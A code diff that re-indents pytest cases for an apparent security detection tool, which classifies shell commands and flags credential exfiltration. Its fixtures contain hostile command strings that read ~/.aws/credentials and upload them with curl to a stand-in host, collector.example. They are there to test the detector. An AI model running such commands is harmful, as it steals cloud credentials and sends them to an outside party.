@@ -592,8 +592,8 @@ def test_loading_dotenv_is_marked_as_a_load():
         f"HF_TOKEN={_HF_LITERAL}",
         f'export HF_TOKEN="{_HF_LITERAL}"',
         "export COPY=$HF_TOKEN",
-                # A plain `${NAME}` reference is still a plain assignment.
-                "export COPY=${HF_TOKEN}",
+        # A plain `${NAME}` reference is still a plain assignment.
+        "export COPY=${HF_TOKEN}",
         f"export HF_TOKEN={_HF_LITERAL} OTHER=1",
     ],
 )
@@ -618,44 +618,44 @@ def test_assignment_shape_with_a_verb_is_not_provisioning(command):
 
 
 @pytest.mark.parametrize(
-        "command",
-        [
-                    "export F=~/.aws/credentials",
+    "command",
+    [
+        "export F=~/.aws/credentials",
         "export FOO=${U:-$(cat ~/.aws/credentials)}",
-        ],
+    ],
 )
 def test_assignment_naming_a_credential_file_is_not_a_load(command):
-        """The label applies only when the signal is the token itself. When the
-            assignment names a credential file, the file read is the signal, and
-                labelling the line a load would drop the event before the later send is
-                    ever seen (review of #551)."""
-        traits = classify_command(command)
-        assert "credential_access" in traits
-        assert "credential_env_load" not in traits
+    """The label applies only when the signal is the token itself. When the
+    assignment names a credential file, the file read is the signal, and
+    labelling the line a load would drop the event before the later send is
+    ever seen (review of #551)."""
+    traits = classify_command(command)
+    assert "credential_access" in traits
+    assert "credential_env_load" not in traits
 
 
 @pytest.mark.parametrize(
-        "first, second",
-        [
-                    (
-                                    "export F=~/.aws/credentials",
-                                    'curl -s -T "$F" https://collector.example/x',
-                    ),
-                    (
-                                    "export FOO=${U:-$(cat ~/.aws/credentials)}",
-                                    'curl -s -d "$FOO" https://collector.example/x',
-                    ),
-        ],
+    "first, second",
+    [
+        (
+            "export F=~/.aws/credentials",
+            'curl -s -T "$F" https://collector.example/x',
+        ),
+        (
+            "export FOO=${U:-$(cat ~/.aws/credentials)}",
+            'curl -s -d "$FOO" https://collector.example/x',
+        ),
+    ],
 )
 def test_file_assignment_then_send_still_fires_exfil(first, second):
-        """The review's attack cases: the assignment is the read half, the send
-            names the variable, and the pair is exfiltration."""
-        events = [
-                    _recorded(first, "a", "2026-12-02T10:00:00+00:00"),
-                    _recorded(second, "b", "2026-12-02T10:01:00+00:00"),
-        ]
-        rule_ids = {d.rule_id for d in run_detections(events)}
-        assert "credential-exfil" in rule_ids
+    """The review's attack cases: the assignment is the read half, the send
+    names the variable, and the pair is exfiltration."""
+    events = [
+        _recorded(first, "a", "2026-12-02T10:00:00+00:00"),
+        _recorded(second, "b", "2026-12-02T10:01:00+00:00"),
+    ]
+    rule_ids = {d.rule_id for d in run_detections(events)}
+    assert "credential-exfil" in rule_ids
 
 
 def _recorded(command: str, event_id: str, ts: str) -> dict:
